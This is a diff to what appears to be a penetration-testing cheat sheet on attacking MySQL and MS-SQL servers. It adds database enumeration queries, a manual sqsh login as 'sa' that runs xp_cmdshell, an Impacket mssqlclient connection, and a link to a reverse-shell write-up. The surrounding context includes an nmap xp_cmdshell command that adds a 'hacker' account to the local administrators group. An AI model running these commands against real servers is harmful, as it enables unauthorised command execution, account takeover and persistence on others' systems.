@@ -17,6 +17,7 @@ $ ls -lh /usr/share/nmap/scripts/ | grep mysql
 -rw-r--r-- 1 root root 3.2K Oct 12 09:29 mysql-variables.nse
 -rw-r--r-- 1 root root 6.9K Oct 12 09:29 mysql-vuln-cve2012-2122.nse
 ```
+
 ```
 $ nmap x.x.x.x -p 3306 -sV --script=
 ```
@@ -34,6 +35,13 @@ mysql -u root -p'root' \
         -D local
 ```
 
+Basic enumeration:
+- `show databases;`
+- `list databases;`
+- `use <database>;`
+- `list tables;`
+- `show tables;`
+- `SELECT * FROM <table>;*`
 
 ### ms-sql
 ```
@@ -63,3 +71,18 @@ $ nmap x.x.x.x -p 1433 -sV --script=ms-sql-xp-cmdshell.nse --script-args mssql.u
 ```
 $ nmap x.x.x.x -p 1433 -sV --script=ms-sql-xp-cmdshell.nse --script-args mssql.username=sa,mssql.password=poiuytrewq,ms-sql-xp-cmdshell.cmd='net localgroup administrators hacker /add'
 ```
+
+Connect manually:
+```
+$ sqsh -S x.x.x.x -U sa -P password
+1> xp_cmdshell 'whoami'
+```
+
+or with Impacket:
+
+```
+$ /opt/impacket-0.9.21/examples > mssqlclient.py username@x.x.x.x
+```
+
+Reference: https://rioasmara.com/2020/05/30/impacket-mssqlclient-reverse-shell/
+
